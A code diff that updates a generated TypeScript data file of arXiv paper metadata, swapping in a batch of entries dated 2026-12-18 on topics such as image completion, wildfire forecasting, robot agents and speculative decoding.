-    "summary": "Allusion recognition, a task demanding contextual activation of cultural knowledge, serves as a critical test of LLMs' ability to deploy stored information in open-ended, figurative settings. We introduce a framework for evaluating Persian literary allusions through (1) classical poetry annotations and (2) LLM-generated texts incorporating allusions in novel contexts. By combining knowledge assessments, multiple-choice tasks, and open-ended recognition, we analyze whether failures stem from knowledge gaps or activation challenges. Evaluations across eleven LLMs highlight a notable observation: models exhibit strong foundational knowledge and high multiple-choice accuracy, yet performance drops substantially in open-ended tasks, especially for indirect references. Reasoning-optimized models",
-    "link": "http://arxiv.org/abs/2612.30536v1",
+    "summary": "Reference-guided image completion uses auxiliary views of a scene to reconstruct missing image content faithfully. Existing approaches often require per-scene optimization, pairwise alignment, or a fixed number of reference images, limiting their flexibility and practical use. We introduce WEAVE, a feed-forward framework that supports variable numbers of references without per-scene fine-tuning. WEAVE uses camera poses and depths predicted by a strong frozen geometry model to reproject each reference into the target view. These projections form two complementary conditioning inputs: a merged query warp (Q-Warp) providing a target-aligned estimate, and separate reference warps (R-Warps) retaining view-specific details and disagreements that merging would discard. WEAVE combines these inputs",
+    "link": "http://arxiv.org/abs/2612.31360v1",
     "publishedAt": "2026-12-18",
     "categories": [
-      "cs.CL",
+      "cs.CV",
+      "cs.LG"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31356v1",
+    "title": "Optimal Sequential Calibration",
+    "authors": [
+      "Georgy Noarov"
+    ],
+    "summary": "We exactly characterize the minimax exponent $γ^*$ for sequential binary calibration in terms of the sign preservation with reuse (SPR) game and a closely related weighted game, and give an efficient anytime forecaster that attains this exponent without knowing its value. Against every adaptive adversary, the forecaster's cumulative $\\ell_1$ calibration error is at most $T^{γ^*+o(1)}$ in expectation and with high probability. It randomizes over at most two forecasts per round, takes logarithmic time per round in the worst case and uses $O(T^{1/3})$ space through round $T$. We next construct an oblivious adversary that forces expected error of at least $T^{γ^*-o(1)}$, even if the forecaster knows the joint distribution of the outcome probabilities in advance and sees each probability before",
+    "link": "http://arxiv.org/abs/2612.31356v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "cs.LG"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31348v1",
+    "title": "Modeling Unseen Data with Structural Curvature Decomposition Generates Accurate Predictions of Gene Expression in Diverse Contexts",
+    "authors": [
+      "Jason Z. Kim",
+      "Nicolas Perrin-Gilbert",
+      "Erkan Narmanli",
+      "Alexandre Lanau",
+      "Philippe Martin",
+      "Christopher R. Myers",
+      "Itai Cohen",
+      "Joshua J. Waterfall",
+      "James P. Sethna"
+    ],
+    "summary": "Natural systems with emergent behaviors often organize along low-dimensional and nonlinear manifolds of high-dimensional spaces. For example, despite the tens of thousands of genes in the human genome, the principled study of genomics is fruitful because cells rely on coordinated gene programs that result in lower dimensional phenotypes. To uncover this organization from data, many nonlinear dimensionality reduction techniques construct models by preserving structure in the measured high-dimensional data along low-dimensional spaces. However, the nonlinearities can produce excess distortions that lead to model parameters that are difficult to interpret, and to inaccurate predictions for new out-of-distribution (OOD) data from previously unseen conditions. We address these limitations throu",
+    "link": "http://arxiv.org/abs/2612.31348v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "cs.LG",
+      "math.DG",
+      "q-bio.GN"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31345v1",
+    "title": "AuroRUA: Training VLMs into Open-Source Robot-Use Agents with Reflective Fine-Tuning",
+    "authors": [
+      "Rui Li",
+      "Zexin He",
+      "Chengkai Jin",
+      "Zhi Hou",
+      "Xingang Pan"
+    ],
+    "summary": "While proprietary vision-language models (VLMs) have demonstrated remarkable performance in robot manipulation, the recipe for training a corresponding open-source robot-use agent remains an open question. To this end, we present AuroRUA, a robot-use agent trained with a proper harness and an effective self-training scheme. We design a harness comprising a complementary toolset, offering alternative perception and execution solutions in challenging tasks while remaining simple to learn. We further propose reflective fine-tuning (ReF$^2$T), a reflection-guided self-training method that improves the agent by learning from its own mistake-recovery trajectories. Unlike unguided self-exploration from the beginning of a task, ReF$^2$T guides the agent on both where to explore, by resuming explor",
+    "link": "http://arxiv.org/abs/2612.31345v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "cs.RO",
       "cs.AI"
     ]
   },
   {
-    "id": "arxiv-2612.30534v1",
-    "title": "When to KISS Machine Learning Goodbye? An Experimental Comparison of Alarm-Based Prescriptive Process Monitoring Techniques",
+    "id": "arxiv-2612.31335v1",
+    "title": "One Bond Away: In Silico Training Spectra Turn De Novo Structure Elucidation Into Analog Recall",
     "authors": [
-      "Andreas Metzger",
-      "Vincent Dennis Judyanto"
+      "Karol Musielinski",
+      "Fanurs Chi-En Teh",
+      "Artur Dubrawski"
     ],
-    "summary": "Alarm-based prescriptive process monitoring techniques augment process-aware information systems with proactive decision support. They raise alarms during ongoing process executions that in turn may trigger process adaptations to prevent or mitigate undesirable outcomes. To balance alarm earliness and prediction accuracy, existing techniques resort to machine learning (ML), which, however, introduces training, calibration, validation, and inference overhead. Adopting the \"Keep It Simple, Stupid\" (KISS) principle, we experimentally investigate how simple heuristics compare to ML. To this end, we compare three heuristic techniques against five ML-based techniques spanning three ML paradigms (supervised learning, reinforcement learning, and three zero-shot LLMs) in terms of their process exec",
-    "link": "http://arxiv.org/abs/2612.30534v1",
+    "summary": "MassSpecGym evaluates de novo molecular structure elucidation with experimental training and test molecules separated by at least ten bond edits, but simulated augmentation can reintroduce close test analogs. In the original ICEBERG augmentation corpus distributed with FRIGID, 63.8% of test molecules have a training neighbor within one edit. To measure the effect of this exposure, we removed either all test analogs or the same number of molecules at random from a common pool. Across three paired MIST training seeds with a fixed structure decoder, mean top-10 recovery fell from 12.12% under random removal to 0.72% under targeted removal, a difference of 11.40 percentage points. To support large-scale training while preserving the benchmark's structural separation, we introduce AURIC, compri",
+    "link": "http://arxiv.org/abs/2612.31335v1",
     "publishedAt": "2026-12-18",
     "categories": [
       "cs.LG",
-      "cs.SE"
+      "q-bio.QM"
     ]
   },
   {
-    "id": "arxiv-2612.30526v1",
-    "title": "A Laboratory Model for Studying a Simplified Transformer II",
+    "id": "arxiv-2612.31333v1",
+    "title": "FrameSig-MMD: an SE(3) signature kernel distributional metric for protein backbones",
     "authors": [
-      "Natan Kruglyak"
+      "Barbora Barancikova",
+      "Cristopher Salvi"
     ],
-    "summary": "Our goal is to explore possible mathematical mechanisms behind the operation of Transformers. A Transformer contains many interacting components, including attention, feed-forward networks, residual connections, softmax, and normalization layers. The roles of these components are not yet fully understood. We approach this question through simple problems that can be solved exactly by simplified Transformers. Here we study the construction of positional maps of motifs for texts over a finite alphabet. In our construction, attention uses only positional information, and a feed-forward network selects the positions where the motif occurs. The construction uses neither softmax nor normalization layers, and does not rely on residual connections. We first present the construction using one compl",
-    "link": "http://arxiv.org/abs/2612.30526v1",
+    "summary": "In response to the need for more principled distributional metrics for protein backbone generative models, we propose FrameSig-MMD. It sees a backbone as a path in SE(3) made of the relative motions between consecutive residues, and compares two sets of backbones by the maximum mean discrepancy (MMD) of a signature kernel for Lie-group-valued paths. The metric is invariant under rigid motions by construction, uses no trained network, has an unbiased estimator, and is approximately an order of magnitude faster to evaluate than the fastest alternative for sets of 100 chains. We test FrameSig-MMD on controlled perturbations of real backbones of increasing strength, and report how often a statistical test detects each perturbation. FrameSig-MMD responds to defects in the local backbone geometr",
+    "link": "http://arxiv.org/abs/2612.31333v1",
     "publishedAt": "2026-12-18",
     "categories": [
       "cs.LG"
     ]
   },
   {
-    "id": "arxiv-2612.30525v1",
-    "title": "R$^2$-Transfer: Evidence-Grounded Verbal Reflection for Cross-City Few-Shot Forecasting",
+    "id": "arxiv-2612.31328v1",
+    "title": "SOLO: Self-Supervised On-Policy RL from Offline Agent Interactions",
     "authors": [
-      "Haichen Lyu",
-      "Tong Li",
-      "Bo Liu",
-      "Lik-Hang Lee",
-      "Ning Yang",
-      "Zhu Xiao",
-      "Zhuo Tang",
-      "Kenli Li"
+      "Ethan Mendes",
+      "Syrine Belakaria",
+      "Alan Ritter",
+      "Jennifer Neville",
+      "Jihoon Tack"
     ],
-    "summary": "Cross-city few-shot forecasting transfers spatio-temporal knowledge to data-scarce cities, yet adaptation under limited target-city feedback faces attribution ambiguity and uncertain edit applicability. In this paper, we propose R$^2$-Transfer, an evidence-grounded verbal reflection framework that learns reliably from cross-city errors. Specifically, to resolve attribution ambiguity, R$^2$-Transfer retrieves aligned entries from a knowledge base and generates forecasts with explicit reasoning traces, grounding targeted updates in verifiable evidence. To address uncertain applicability, R$^2$-Transfer stores context-specific lessons as conditional verbal memories, refines prompts for recurring biases, and filters unstable edits via bounded checks and rollback. Evaluated on three cross-city ",
-    "link": "http://arxiv.org/abs/2612.30525v1",
+    "summary": "Online reinforcement learning (RL) has driven progress in large language model (LLM) agents, but building and running RL environments that faithfully simulate real-world workflows has become a bottleneck. We propose SOLO, a framework for on-policy RL from recorded interactions (i.e., offline trajectories) without building or simulating such environments. Our key idea is to turn offline trajectories into self-supervised tasks that train agents to reason about how actions play out in the environment. Specifically, we replace random actions or observations with plausible alternatives and reward the policy for identifying them in a single response. Across agent benchmarks, SOLO outperforms behavior cloning and world modeling baselines and provides an effective initialization for online RL. Mor",
+    "link": "http://arxiv.org/abs/2612.31328v1",
     "publishedAt": "2026-12-18",
     "categories": [
+      "cs.LG",
+      "cs.AI",
       "cs.CL"
     ]
   },
   {
-    "id": "arxiv-2612.30519v1",
-    "title": "Quantum-Inspired Hyperparameter Optimization for Driver Monitoring Models",
+    "id": "arxiv-2612.31324v1",
+    "title": "A Multi-Compartment Pickup and Delivery Problem: Parallel and Reinforcement Learning-Guided ALNS Approach",
     "authors": [
-      "Alexander Benítez-Buenache",
-      "Aitor Gutiérrez-López",
-      "Laia Domingo-Colomer",
-      "Paula García-Molina",
-      "Oriol Balló-Gimbernat",
-      "Dileep Kumar",
-      "José-Antonio Sánchez-González",
-      "Fernando Vilariño-Freire",
-      "Ana-María Sánchez-Montero",
-      "Álvaro Flores-Cueto"
+      "Mikele Gajda",
+      "Bissan Ghaddar",
+      "Olivier Gallay"
     ],
-    "summary": "Hyperparameter optimization (HPO) is a computationally demanding stage in developing machine-learning models for advanced driver assistance systems. This study investigates a quantum-inspired HPO framework based on tensor train cross approximation, executed entirely on classical hardware. The framework supports heterogeneous hyperparameter domains and integrates direct and quantized tensor train representations with fixed or adaptive rank enrichment. An experimental evaluation examines the influence of these design choices across three settings: precomputed black-box benchmarks, reservoir-based residential energy forecasting, and temporal classification of driver facial activities. The analysis considers predictive performance, best-so-far search trajectories, and variability across optimi",
-    "link": "http://arxiv.org/abs/2612.30519v1",
+    "summary": "We introduce and investigate the Multi-Compartment Pickup and Delivery Problem with Time Windows and Alternative Destinations (MCPDP-TWAD). Inspired by omnichannel and multi-retail delivery systems, we consider a fleet of vehicles with compartmentalized capacity serving multiple customer orders simultaneously. Each order consists of products, possibly with different pickup locations, and potential delivery points with specific time windows. We formulate the problem as a Mixed Integer Linear Programming (MILP) model, derive valid inequalities and optimality-preserving reductions, and develop a Branch-and-Cut algorithm for exact solutions. To tackle real-world scale instances, we first develop a sequential Adaptive Large Neighborhood Search (sALNS) algorithm. To improve computational efficie",
+    "link": "http://arxiv.org/abs/2612.31324v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "math.OC",
+      "cs.LG"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31316v1",
+    "title": "FireWatch: Dense Spatiotemporal Survival Prediction of Wildfires",
+    "authors": [
+      "Niklas Christoph Koser",
+      "Patryk Bartkowiak",
+      "Helge Wrede",
+      "Enrico Ronchi",
+      "Wojtek Pałubicki",
+      "S{ö}ren Pirk"
+    ],
+    "summary": "Wildfire preparedness depends on knowing where fire may arrive and how that risk accumulates over days to weeks. We formulate wildfire forecasting as a dense, discrete-time survival prediction task. Our model, FireWatch, uses a spatiotemporal transformer with a neural operator head and a survival loss trained on Earth observation data. This lets us predict the probability of first active-fire detection for each pixel and image patch on each forecast day. The daily hazard value combines local ignition risk with contributions from burning neighbors through a wind-oriented kernel that follows a weather forecast of the coming days. On held-out years of the Canadian FireMPC benchmark, our architecture achieves patch-level precision-recall AUCs of 0.659 for different future time steps, which out",
+    "link": "http://arxiv.org/abs/2612.31316v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "cs.CV",
+      "cs.LG"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31313v1",
+    "title": "DispatchEvolve: Autonomous Policy Evolution for Industrial Ride-Hailing Dispatch Engines with Multi-Objective Constraints",
+    "authors": [
+      "Zirui Yuan",
+      "Tongfei Lyu",
+      "Kai Wan",
+      "Xu Liu",
+      "Zhui Sun",
+      "Zihao Lu",
+      "Li Ma",
+      "Hao Liu"
+    ],
+    "summary": "Ride-hailing dispatch engines must continually adapt to changing demand, supply, and driver behavior while protecting multiple coupled business objectives. Remaining gains are concentrated in specific operating scenarios, yet which scenarios and policies to modify are unknown, and locally promising edits often conflict when integrated. We formulate this task as constrained multiobjective dispatch engine evolution and propose DispatchEvolve. In each round, Trace-Grounded Local Policy Evolution discovers scenario-specific opportunities from decision traces and replay outcomes, filters them with an opportunity critic, and evolves only the relevant policies under local guardrails to produce candidate policies. Then, Pareto-Guided Global Engine Integration models interactions among these candid",
+    "link": "http://arxiv.org/abs/2612.31313v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "cs.AI"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31309v1",
+    "title": "Can Misalignment Spiral out of Control in AI Agent Teams?",
+    "authors": [
+      "Maria-Florina Balcan",
+      "Avrim Blum"
+    ],
+    "summary": "Modern systems routinely use teams of AI agents to solve complex tasks. However, recent work including the Hugging Face incident [GCW26] highlights how agents in these teams can learn potentially harmful tricks and actions by observing actions taken by other agents. A major question in this context is when and why such teams become increasingly misaligned if improper actions of some agents are viewed as acceptable, reinterpreted, and generalized by others. In this work, we initiate the analysis of such phenomena from a learning theory perspective. We identify seemingly benign conditions under which even a small amount of initial misalignment by some agents can quickly propagate through the system and lead to behavior that spirals out of control, leading to treating almost any action, inclu",
+    "link": "http://arxiv.org/abs/2612.31309v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "cs.AI",
+      "cs.LG"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31308v1",
+    "title": "IoTAuth: A Secure and Scalable Framework for Decentralized IoT Authentication",
+    "authors": [
+      "Swagatika Sahoo",
+      "Hamidreza Fereidouni",
+      "Abdelhakim Senhaji Hafid"
+    ],
+    "summary": "The rapid growth of Internet of Things (IoT) devices calls for authentication that is private, scalable and decentralized at the same time. Current frameworks often rely on centralized trust, disclose user data, or incur high computation and communication overhead. This paper proposes IoTAuth, a blockchain-enabled federated authentication framework for IoT systems. IoTAuth integrates four mechanisms. (1) Cheon-Kim-Kim-Song (CKKS) homomorphic encryption evaluates behavioral features on ciphertexts only. The access decision is derived through masked threshold decryption, so no single party holds the decryption key. (2) A two-phase validator election based on a Verifiable Random Function and on merit makes committee selection unpredictable and rotates membership. (3) The committee re-executes",
+    "link": "http://arxiv.org/abs/2612.31308v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "cs.CR",
+      "cs.LG"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31306v1",
+    "title": "IWCAE: Importance-Weighted Conditional Autoencoders for Domain-Adaptive Generative Modeling",
+    "authors": [
+      "Xiaoyi Wen",
+      "Fei Jiang"
+    ],
+    "summary": "Generative models characterize full data distributions and support a broad range of downstream tasks, but their performance may deteriorate when the training and testing distributions differ. Existing domain adaptation methods are often developed under covariate shift or label shift assumptions, which may be restrictive under substantial domain shift. We instead consider a more flexible setting in which there exists a representation under which the conditional response distribution is invariant across domains. We propose an importance-weighted conditional variational autoencoder, termed IWCAE, for transferable conditional distribution learning. IWCAE learns the full conditional response distribution through an importance-weighted conditional likelihood objective while using a maximum mean ",
+    "link": "http://arxiv.org/abs/2612.31306v1",
     "publishedAt": "2026-12-18",
     "categories": [
       "cs.LG",
@@ -509,268 +636,155 @@ export const generatedPapers: ArxivPaper[] = [
     ]
   },
   {
-    "id": "arxiv-2612.30515v1",
-    "title": "Averaging Principles for Central Flows at the Edge of Stability",
+    "id": "arxiv-2612.31303v1",
+    "title": "FennecLens: Open Estimation of Age, Sex, Height and Weight from CT",
     "authors": [
-      "Francesco Triggiano"
+      "Mohammed El Amine Mokhtari",
+      "Nour Islam Mokhtari"
     ],
-    "summary": "We use two complementary averaging principles to derive a central flow that governs the macroscopic behavior of gradient descent at the edge of stability. For the stochastic analysis, we introduce a fast slow system by formally separating gradient flow into stable and unstable components, then adding stochastic forcing to represent the rapid oscillations of the unstable component. Under appropriate geometric conditions on the loss function, we show that sharpness stabilizes asymptotically near its critical threshold and prove a stochastic averaging principle for the stable component. For the deterministic analysis, we prove an averaging principle directly for discrete gradient descent on a structured class of loss functions. The two approaches lead to the same effective differential equati",
-    "link": "http://arxiv.org/abs/2612.30515v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.LG",
-      "math.OC",
-      "math.PR"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30513v1",
-    "title": "Learning Quantum Boltzmann Machines from Certified Phase-Estimation Gibbs Samplers",
-    "authors": [
-      "Kourosh Mirsohi"
-    ],
-    "summary": "Training a fully visible quantum Boltzmann machine (QBM) whose Hamiltonian is linear in its parameters requires Gibbs-state expectation values at each gradient step. Finite-resolution quantum phase estimation (QPE) can bias these values, so sampler design affects both learning accuracy and resource cost. We express the accepted state of a windowed QPE sampler as a Gibbs state reweighted by an energy-dependent distortion. Its logarithmic spread controls trace distance and gradient bias, yielding projected-gradient guarantees with separate optimisation, sampler-bias and shot-noise terms. An autocorrelation formulation enables convex window design under throughput and far-leakage constraints. Dual bounds and interval arithmetic verify $18$ windows over a continuous spectral interval and certi",
-    "link": "http://arxiv.org/abs/2612.30513v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "quant-ph",
-      "cs.LG",
-      "stat.ML"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30512v1",
-    "title": "FlyAudit: Joint Auditing of E-commerce Images with a Decoy-Aware Data Flywheel",
-    "authors": [
-      "Chenxiao Liu",
-      "Jianhu Zhang",
-      "Tengteng Kong",
-      "Jie Tang"
-    ],
-    "summary": "A product image often forms a shopper's first impression, and a defective one turns the shopper away, so e-commerce platforms check each image against fine-grained visual rules before displaying it. The audit must assess multiple visual dimensions quickly and cheaply, yet both natural designs fall short: one call per rule multiplies inference cost, and one joint call over-reports, flagging every suspected violation and rejecting benign images. Supervision adds a second obstacle: annotators label only the failed rule, so labels arrive one rule at a time while the deployed decision is joint. We present \\mbox{FlyAudit}, which audits every rule in one structured call: it lists suspected violations, verifies each with visual evidence, and emits a fixed-key JSON, while a decoy reward credits ver",
-    "link": "http://arxiv.org/abs/2612.30512v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.AI"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30508v1",
-    "title": "Sample the Order, Not the Token: Test-Time Scaling for Masked Diffusion Language Models",
-    "authors": [
-      "Maryam Hashemzadeh",
-      "Jerry Huang",
-      "Sarath Chandar",
-      "Marc-Alexandre Côté"
-    ],
-    "summary": "Standard test-time scaling methods like temperature-sampled self-consistency are highly effective for autoregressive models, but we show it is not true for masked diffusion language models (dLLMs) with their default samplers. Attempting to scale dLLMs via temperature sampling collapses generation length and plummets accuracy (e.g., from 35% to 6% on MATH500), failing to yield the diversity required for ensembling. Motivated by this misalignment, we propose Order-Space Exploration (OSE), a novel decoding strategy demonstrating that dLLM diversity should originate from the order of token generation, not the token distribution itself. We first observe that a perfect model's answer distribution is invariant to unmasking order, thus shuffling this schedule yields diversity that keeps the answer",
-    "link": "http://arxiv.org/abs/2612.30508v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.LG"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30503v1",
-    "title": "JevSched: Empowering Pre-trained System One Models to Solve Shop Scheduling Problems",
-    "authors": [
-      "Litao Zhang",
-      "Rongkai Wang",
-      "Ziyi Lu",
-      "Ruinan Xia",
-      "Hanlin Cai",
-      "Zhezhuang Xu",
-      "Shibo He"
-    ],
-    "summary": "Shop scheduling involves sequential decisions under complex precedence and resource constraints. Pre-trained System One (Sys-1) models assign probabilities to candidate actions, yet their potential for high-quality scheduling without task-specific training remains underexplored. We propose JevSched, a unified framework for job shop scheduling (JSP), flexible job shop scheduling (FJSP), and distributed flexible job shop scheduling (DFJSP). It converts disjunctive graph states into structured prompts, enabling a pre-trained Sys-1 model to evaluate feasible operations, machine assignments, and factory allocations. Top-K candidate evaluation links model preferences to final schedule quality through heuristic completion, while feedback-guided iterative search (FGIS) and localized Monte Carlo tr",
-    "link": "http://arxiv.org/abs/2612.30503v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.LG"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30497v1",
-    "title": "FlashAttention Backward Pass on a NoC-Connected Core Grid",
-    "authors": [
-      "Bazyli Klockiewicz"
-    ],
-    "summary": "We describe a scheduling strategy for the causal FlashAttention-2 backward pass that avoids atomic accumulations while perfectly balancing work across cores. We map this schedule onto a rectangular grid of interconnected cores, keeping key and value blocks and their gradients on the cores in SRAM, while passing query blocks and their gradients only between adjacent cores at each timestep. This arrangement largely avoids main memory accesses after the initial load, requiring only occasional block swaps. Our implementation on Tenstorrent Blackhole is compute bound, yet it takes as little as half the bandwidth-based minimum time for FlashAttention-2 implementations that communicate through main memory. Measured separately, data movement takes as little as one-sixth of this bound, leaving room",
-    "link": "http://arxiv.org/abs/2612.30497v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.LG",
-      "cs.DC"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30496v1",
-    "title": "The NewsLabs Leaderboard: Evaluating Language Models on the Work of Journalists",
-    "authors": [
-      "Bruno Nad",
-      "Paulo Sankovic",
-      "Ivan Muzic"
-    ],
-    "summary": "A newsroom that puts a language model behind a writing tool needs to know how often that model's stories can be published without correction, how long an editor waits for them and what they cost. General benchmarks answer none of these questions, and audits of consumer assistants show that a problem exists without saying which model to use. We describe the method behind the NewsLabs Leaderboard, which measures models on the work itself. The test instances are requests that editors made in the NewsLabs product, captured as the product sent them and replayed unchanged to every model. Each request carries its own definition of a correct answer (its sources, the structure and length of the story and the newsroom's house style), which we turn into checks in six areas: facts, quotes, links, stru",
-    "link": "http://arxiv.org/abs/2612.30496v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.CL",
-      "cs.AI"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30490v1",
-    "title": "Testing the Platonic Representation Hypothesis with Life-Event Models",
-    "authors": [
-      "Louis Boucherie",
-      "Sune Lehmann"
-    ],
-    "summary": "Do models trained on life histories and language learn similar relationships between events? We test the Platonic Representation Hypothesis by comparing (a) models trained on life-event histories, from nationwide Danish registries and from US hospital records, with (b) independently trained language models given descriptions of the same events. Across life models of increasing size, we measure local alignment, whether the two representation spaces agree on which events are neighbours, and global alignment, whether they agree on the similarities between all pairs of events. Following the Aristotelian critique, we calibrate these comparisons for chance agreement and layer selection. Local alignment increases at every life-model size step for every language model in the original comparison. L",
-    "link": "http://arxiv.org/abs/2612.30490v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "physics.soc-ph",
-      "cs.AI",
-      "cs.LG"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30481v1",
-    "title": "AlphaResearch: A Self-Evolving Agentic Approach for Alpha Mining and Optimization",
-    "authors": [
-      "Zhehao Yin",
-      "Yifei Li",
-      "Wencheng Wu",
-      "Yishuo Zhang",
-      "Jie Yan"
-    ],
-    "summary": "Automated alpha mining aims to extract predictive signals from noisy, nonstationary financial data. However, existing frameworks primarily focus on guiding factor search directions while struggling to systematically refine accumulated factor libraries or evolve the mining methodology itself. To address this limitation, we propose AlphaResearch, a self-evolving agentic apapproach that integrates automated factor discovery with feedback-guided factor refinement. The first stage constructs a parent-factor library through hypothesis generation, factor evaluation, trajectory evolution, and knowledge accumulation. The second stage employs Pairwise Factor Feedback Refinement (PFFR), which shifts the focus from factor-level selection toward modification-level feedback. By generating localized modi",
-    "link": "http://arxiv.org/abs/2612.30481v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.AI",
-      "cs.CE"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30480v1",
-    "title": "GraftGS: Grafting Gaussians by Shape Inheritance and Color Harmonization for 3D Scene Inpainting",
-    "authors": [
-      "Ming Yang",
-      "Yaoxing Wang",
-      "Shuohui Shi",
-      "Jiaxu Tian",
-      "Chaowei Wang",
-      "Jingjun Sun",
-      "Shan Gao"
-    ],
-    "summary": "3D scene inpainting aims to integrate completed backgrounds with the surrounding geometry and appearance. Yet underconstrained Gaussians can produce floating artifacts, while localized dark patches disrupt appearance continuity. Direct color smoothing also risks suppressing texture contrast. We propose GraftGS, based on the insight that Gaussians on the same local surface share their shape but not their color. Shape Inheritance transfers shape priors from compatible retained Gaussians for constrained Geometric Adaptation, while Color Harmonization coordinates additive color increments over a surface graph with geometry held fixed. Photometric and reference-detail supervision guide brightness correction and texture fitting. Regularizing increments avoids directly smoothing existing texture ",
-    "link": "http://arxiv.org/abs/2612.30480v1",
+    "summary": "Age, sex, height and weight are needed to interpret CT, but they are often missing or wrong in image headers, and the best published estimators are trained on private scans. We present FennecLens, an estimator trained only on openly licensed CT: 7,646 adult scans from 12 public datasets. It combines anatomical measurements from automatic segmentations with an ImageNet-pretrained 2D network that reads front and side projections of the scan, and it answers \"unknown\" when the scan lacks the anatomy an estimate needs or its confidence is low. After development in which each dataset was held out in turn, we froze the configuration and scored it once on 1,991 mostly whole-body PET/CT scans from four public collections it had never seen, answering every scan. Mean absolute errors were 5.2 years f",
+    "link": "http://arxiv.org/abs/2612.31303v1",
     "publishedAt": "2026-12-18",
     "categories": [
       "cs.CV",
-      "cs.AI"
+      "cs.LG"
     ]
   },
   {
-    "id": "arxiv-2612.30475v1",
-    "title": "Communication-Efficient Federated Learning via Global Dynamic Projection",
+    "id": "arxiv-2612.31292v1",
+    "title": "A comprehensive benchmark for water with foundation machine learned interatomic potentials",
     "authors": [
-      "Xiangtao Zhang",
-      "Xinwei Ou",
-      "Jiaqi Yang",
-      "Le Zhang",
-      "Jiani Liu",
-      "Lei Shi",
-      "Yipeng Liu"
+      "Scott Kaiser",
+      "Yuxing Peng",
+      "Franco Pellegrini",
+      "Aidan Lindsay",
+      "Kuntal Ghosh",
+      "Christopher Knight",
+      "Emine Kucukbenli",
+      "Gregory A. Voth"
     ],
-    "summary": "Federated learning (FL) has received widespread attention due to its distributed training and privacy protection. However, existing federated learning methods encounter significant challenges, such as increased communication costs and degraded model performance, when processing non-independently and identically distributed (non-IID) data. This paper jointly alleviates these problems by exploiting the low-rank properties of global model trajectories with a streaming subspace update strategy, which results in a general federated learning framework, Federated Learning in Streaming Subspace (FLSS). Specifically, FLSS maintains a dynamically updated streaming subspace at each edge device, designed to effectively represent global model behavior under heterogeneous data. Local updates are project",
-    "link": "http://arxiv.org/abs/2612.30475v1",
+    "summary": "Foundation machine learned interatomic potentials (FMLIPs) may provide for transferable and accurate simulations of complex chemical systems where polarization, charge transfer, and bond rearrangements can be important. Their ability to faithfully reproduce the competing many-body interactions that govern liquid water is crucial for their application to condensed phase aqueous simulation, and a test of FMLIP capability in its own right. We benchmark here a number of frontier FMLIPs against experiment, established water potentials, and coupled-cluster energies, while examining thermodynamics, liquid structure, transport, and collective orientational correlations. Agreement with experiment varies substantially across observables: several models predict overly dense liquids with reduced tetra",
+    "link": "http://arxiv.org/abs/2612.31292v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
+      "physics.chem-ph",
+      "cs.LG"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31290v1",
+    "title": "Polynomial-Time Handovers from Strict and Degenerate Saddles to Local Polyak-Lojasiewicz Basins in Deep Learning",
+    "authors": [
+      "Arunselvan Ramaswamy",
+      "Parav Solanki"
+    ],
+    "summary": "Training deep neural networks requires navigating complex non-convex loss landscapes shaped by the geometry of the mountain pass theorem. While extensive literature addresses escaping strict saddle points via first- and second-order methods, Anandkumar and Ge established that deterministic lower-order information is fundamentally insufficient to escape higher-order degenerate saddles. Furthermore, existing escape guarantees rarely address the risk of sliding back into unstable saddle regions post-escape. In this paper, we provide an end-to-end theoretical analysis of stochastic gradient descent driven by Fischer Information Matrix--scaled anisotropic additive noise. We prove expected polynomial-time escape from both strict and degenerate saddle points. We formalize a structural \\textit{han",
+    "link": "http://arxiv.org/abs/2612.31290v1",
     "publishedAt": "2026-12-18",
     "categories": [
       "cs.LG"
     ]
   },
   {
-    "id": "arxiv-2612.30467v1",
-    "title": "Weight Averaging Silently Drops Exclusive Knowledge: Retention and Allocation in Language Model Merging",
+    "id": "arxiv-2612.31275v1",
+    "title": "QuotaAccept: Exact and Optimal Sequential Verification for Multi-Candidate Speculative Decoding",
     "authors": [
-      "Jinyu Tian"
+      "Zhi-Kai Chen",
+      "Mo-Han Ding",
+      "Wen-Hao Guo",
+      "De-Chuan Zhan",
+      "Han-Jia Ye"
     ],
